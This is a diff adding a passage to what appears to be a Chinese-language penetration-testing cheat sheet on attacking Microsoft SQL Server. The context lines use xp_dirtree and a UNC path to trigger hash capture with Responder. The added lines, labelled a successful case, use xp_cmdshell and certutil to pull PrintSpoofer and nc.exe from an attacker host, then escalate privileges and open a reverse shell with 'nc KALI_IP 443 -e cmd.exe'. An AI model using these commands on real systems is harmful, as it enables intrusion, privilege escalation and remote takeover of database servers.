@@ -2311,6 +2311,21 @@ impacket-mssqlclient $DOMAIN/"$USER:$PASS@$IP" -windows-auth   # Windows 本地�
  EXEC master..xp_dirtree 'C:\inetpub\wwwroot', 1, 1;  # -- 检查 Web 根目录
  EXEC MASTER.sys.xp_dirtree '\\$IP\test', 1, 1     # 先开 responder  然后回头访问触发                        
  xp_dirtree 是 SQL Server 的扩展存储过程,可以列出指定目录下的文件和子目录。
+
+一下是成功案例
+上传 PrintSpoofer
+```
+EXEC xp_cmdshell 'certutil -urlcache -split -f http://KALI_IP:8000/PrintSpoofer64.exe C:\Users\Public\PrintSpoofer.exe';
+上传nc
+```
+EXEC xp_cmdshell 'certutil -urlcache -split -f http://KALI_IP:8000/nc.exe C:\Users\Public\nc.exe';
+```
+执行， 注意cmd 是当前shell的路径， nc和PrintSpoofer 都用绝对路径运行（这个shell cd 出不去的，所以都用绝对路径）
+```
+EXEC xp_cmdshell 'C:\Users\Public\PrintSpoofer.exe -c "C:\Windows\System32\cmd.exe /c C:\Users\Public\nc.exe KALI_IP 443 -e cmd.exe"';
+```
+```
+
  
  #正常作业命令
  
